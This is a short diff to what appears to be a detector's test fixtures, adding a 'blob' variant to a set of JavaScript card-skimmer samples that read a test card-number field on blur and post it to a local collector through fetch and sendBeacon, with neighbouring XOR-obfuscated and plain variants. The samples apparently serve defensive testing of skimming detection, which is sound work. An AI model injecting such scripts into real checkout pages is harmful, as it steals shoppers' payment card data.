@@ -1052,6 +1052,16 @@ SKIMS = {
     fetch('http://localhost:PORT/collect?k=blur', {method: 'POST', body: 'num=' + n.value}).catch(() => {});
   });
 })();""",
+    # sends the number as a Blob body, through fetch and through sendBeacon (CDP gives no inline bytes)
+    "blob": """(() => {
+  const n = document.getElementById('testcard-card-number');
+  n.addEventListener('blur', () => {
+    const data = JSON.stringify({cc: n.value});
+    fetch('http://localhost:PORT/collect?k=blobfetch', {method: 'POST',
+      body: new Blob([data], {type: 'text/plain'})}).catch(() => {});
+    navigator.sendBeacon('http://localhost:PORT/collect?k=beacon', new Blob([data], {type: 'text/plain'}));
+  });
+})();""",
     # XORs the number before sending it: no match in the request, only the read
     "xor": """(() => {
   const n = document.getElementById('testcard-card-number');
